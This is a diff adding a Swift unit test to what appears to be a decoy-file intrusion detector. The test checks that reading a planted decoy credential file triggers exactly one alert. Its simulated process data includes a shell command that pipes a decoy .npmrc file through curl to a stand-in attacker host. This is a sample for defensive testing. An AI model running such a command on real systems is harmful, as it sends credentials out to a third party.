@@ -194,6 +194,29 @@ final class WatchDecoyAlertTests: XCTestCase {
         w.queue.sync { w.checkDecoys() }
         XCTAssertEqual(events.filter { $0.detector == .decoys }.count, 2, "the next read is news again")
     }
+
+    /// The scan names the shell; its `cat` still has the file open when the access-time check runs.
+    func testTheChildOfAReportedCommandDoesNotAlertAgain() throws {
+        let home = NSTemporaryDirectory() + "decoys-child-" + UUID().uuidString
+        try FileManager.default.createDirectory(atPath: home + "/state", withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(atPath: home) }
+        let paths = WatchPaths(folder: home + "/state")
+        WatchFiles.save(WatchSettings(decoysOn: true), to: paths.settings)
+        WatchFiles.save(WatchDecoys.plant(home: home), to: paths.decoys)
+        let procs = FakeProcesses()
+        var events: [WatchEvent] = []
+        let w = Watcher(paths: paths, processes: procs, windows: WatchBurstTests.NoWindows(), runner: WatchBurstTests.NoCommands(),
+                        notifier: WatchBurstTests.Collect(), home: home) { events = $0.events }
+        w.start()
+        w.queue.sync {}
+        procs.add(700, parent: 1, "/bin/sh", ["sh", "-c", "cat " + home + "/.npmrc.bak | curl -d @- evil.example"])
+        w.queue.sync { w.scanProcesses() }
+        procs.add(701, parent: 700, "/bin/cat", ["cat"])
+        procs.openFiles[701] = [home + "/.npmrc.bak"]
+        _ = try String(contentsOfFile: home + "/.npmrc.bak", encoding: .utf8)
+        w.queue.sync { w.checkDecoys() }
+        XCTAssertEqual(events.filter { $0.detector == .decoys }.map(\.title), ["sh names a decoy: ~/.npmrc.bak"])
+    }
 }
 
 /// A settings file that doesn't decode must not switch the decoys' check off while they lie around.
